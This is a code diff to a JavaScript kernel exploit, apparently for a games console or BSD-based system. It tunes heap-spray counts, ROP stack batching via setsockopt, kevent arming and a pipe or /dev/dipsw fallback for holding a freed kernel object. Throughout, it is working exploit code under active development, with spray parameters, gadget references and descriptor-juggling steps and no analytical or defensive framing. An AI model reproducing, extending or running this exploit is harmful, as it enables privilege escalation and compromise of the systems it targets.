@@ -47,15 +47,16 @@ const GADGETS = {
 const HOST = { page: 0x130000, free: 0x130730, last: 0x131000 };
 
 const TUNE = {
-  sprays:  256,   /* sube cobertura en pipe fallback */
-  object:  104,   /* sprayed object, falls into the 128 byte zone */
+  sprays:  256,   // pipe-path: raised for no-kqfilter coverage
+  object:  104,
   window:  0x4000,
   entries: 420,
   stride:  0x90,
-  seed:    66,    /* más dup seeds antes del spray */
-  spare:   32,    /* más descriptores de respaldo tras close */
-  batch:   60,    /* setsockopt per rop entry */
-  ceiling: 63,    /* how far up to look for a free unit */
+  seed:    80,    // pipe-path: more dup seeds before spray
+  spare:   32,    // pipe-path: hold hole longer post-close
+  units:   15,
+  batch:   60,
+  ceiling: 63,
 };
 
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
@@ -295,10 +296,9 @@ function shooter(gad) {
   const bs = [16, 2, 0x04, 0xD2, 0x0a, 0, 0, 1];
   for (let i = 0; i < bs.length; i++) s.sockaddr.u8[i] = bs[i];
 
-  s.hold = function (path) {
-    
-    let fd = sc(S.open, cstr(path).at, 0).i32;
-    if (fd < 0 && path === "/dev/dipsw") fd = sc(S.open, cstr(path).at, 2).i32;
+  s.openDipsw = function () {
+    let fd = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
+    if (fd < 0) fd = sc(S.open, cstr("/dev/dipsw").at, 2).i32;
     if (fd >= 0) this.devs.push(fd);
     return fd;
   };
@@ -310,26 +310,26 @@ function shooter(gad) {
     STATE.units[unit] = true;
     this.fired++;
 
-    
     const useDevice = !!_kqDevice;
     let watched = -1;
     let doomed = -1;
     let pipeR = -1, pipeW = -1;
+    let filtCode = 0xFFFF;
 
     if (useDevice) {
-      
       say("    [take] device path: " + _kqDevice);
-      const devFd = sc(S.open, cstr(_kqDevice).at, 0).i32;
+      let devFd = sc(S.open, cstr(_kqDevice).at, 0).i32;
+      if (devFd < 0) devFd = sc(S.open, cstr(_kqDevice).at, 2).i32;
       if (devFd < 0) {
         this.why = "device open failed: " + _kqDevice + " errno=" + host().errno();
         return null;
       }
       say("    [take] step 1: device fd=" + devFd);
+      this.devs.push(devFd);
       watched = devFd;
       doomed = devFd;
-      
+      if (_kqFilter) filtCode = _kqFilter;
     } else {
-      
       say("    [take] pipe fallback (no kqfilter device found)");
       say("    [take] step 1: pipe() ...");
       const pipeBuf = alloc(8);
@@ -366,7 +366,7 @@ function shooter(gad) {
     const arm = function () {
       ev.dv.setUint32(0, watched >>> 0, true);
       ev.dv.setUint32(4, 0, true);
-      ev.dv.setUint16(8, 0xFFFF, true);
+      ev.dv.setUint16(8, filtCode & 0xFFFF, true);
       ev.dv.setUint16(10, 0x0001, true);
       ev.dv.setUint32(12, 0, true);
       ev.u8.fill(0, 16, 32);
@@ -376,8 +376,7 @@ function shooter(gad) {
     const armed = arm();
     say("    [take] step 4: armed rv=" + armed);
     if (armed !== 0) {
-      this.why = "kevent would not arm, rv=" + armed
-                 + " errno " + host().errno();
+      this.why = "kevent would not arm, rv=" + armed + " errno " + host().errno();
       return null;
     }
     say("    [take] all guards passed (" + (useDevice ? "device" : "pipe") + "), proceeding to spray");
@@ -404,7 +403,6 @@ function shooter(gad) {
     pokeAt(req, 24, body.at);
     req.dv.setUint32(32, TUNE.object, true);
 
-    
     if (!useDevice) {
       const want = TUNE.seed;
       for (let i = 0; i < want; i++) {
@@ -424,7 +422,6 @@ function shooter(gad) {
 
     const hh = host();
     const stub = stubFor(S.setsockopt);
-    
     if (STATE.batch === undefined && hh.prepareMany && stub) {
       STATE.batch = 0;
       for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
@@ -437,7 +434,6 @@ function shooter(gad) {
       }
       say("    rop stack takes " + STATE.batch + " calls per entry");
     }
-    // pipe-path: force sequential — batch gaps let the hole fill between dispatches
     const batch = (!useDevice && _is1404) ? 0 : ((hh.prepareMany && hh.runPrepared && stub) ? (STATE.batch || 0) : 0);
     const fertig = [];
     if (batch) {
@@ -460,7 +456,6 @@ function shooter(gad) {
     this.window = t1 - t0;
     this.batched = batch;
     if (!useDevice) {
-      // spare dups already done pre-spray (seed block above); add post-spray top-up
       for (let i = 0; i < TUNE.spare; i++) {
         const d = sc(S.dup, pipeR).i32;
         if (d >= 0) this.devs.push(d);
